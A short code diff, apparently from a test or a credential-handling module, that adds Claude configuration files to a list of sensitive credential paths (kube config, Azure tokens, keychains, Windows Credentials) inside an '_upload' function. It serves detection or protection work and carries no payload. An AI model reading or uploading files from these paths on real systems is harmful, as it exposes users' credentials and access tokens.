@@ -132,6 +132,8 @@ async def _upload(srv, path: Path | str):
         ((".kube", "config"), "~/.kube"),
         ((".azure", "accessTokens.json"), "~/.azure"),
         ((".claude", ".credentials.json"), "~/.claude"),
+        ((".claude.json",), "~/.claude.json"),
+        ((".claude.json.backup",), "~/.claude.json"),
         (("Library", "Keychains", "login.keychain-db"), "keychains"),
         (
             ("AppData", "Roaming", "Microsoft", "Credentials", "C0FFEE"),
